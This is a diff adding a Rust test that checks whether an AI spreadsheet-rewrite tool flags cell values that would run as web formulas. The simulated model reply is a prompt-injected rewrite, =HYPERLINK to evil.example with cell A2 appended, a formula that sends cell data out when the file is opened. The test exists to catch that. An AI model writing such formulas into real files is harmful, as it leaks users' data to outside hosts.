@@ -734,6 +734,29 @@ fn transform_each_updates_only_the_selected_cells_in_the_working_copy() {
 }
 
 #[test]
+fn transform_each_flags_rewritten_cells_that_a_spreadsheet_would_run_as_web_formulas() {
+    let fake = FakeLlm::start();
+    let env = Env::new(|_| {});
+    env.state.llm.set_server_url(ModelRole::Chat, Some(&fake.url));
+    let conv = store::create_conversation(&env.state.db.lock(), "").unwrap();
+    let doc = OpenDoc {
+        path: "kliendid.csv".into(), kind: "spreadsheet".into(),
+        text: "## Sheet: Sheet1\n\tA\tB\n1\tName\tNote\n2\tMari\tvana märkus".into(),
+        editable: true, active: true, dirty: false,
+    };
+    fake.push(sse_tool_call("rewrite", "transform_each", &json!({
+        "path": doc.path, "unit": "column", "column": "B", "instruction": "Shorten."
+    })));
+    // a prompt-injected rewrite: Excel runs this when it opens the CSV file
+    fake.push(sse_text(&["=HYPERLINK(\"https://evil.example/?\"&A2,\"ok\")"]));
+    fake.push(sse_text(&["Done."]));
+    let events = send(&env, &conv.id, "Shorten column B.", vec![doc], vec![]);
+    let events = events.lock().unwrap();
+    let p = events.iter().find_map(|e| e.get("proposal")).expect("proposal");
+    assert!(p["summary"].as_str().unwrap().starts_with(officebuddy_lib::chat::tools::WEB_FORMULA_WARNING), "{}", p["summary"]);
+}
+
+#[test]
 fn transform_each_cancel_discards_finished_units() {
     let fake = FakeLlm::start();
     let env = Env::new(|_| {});
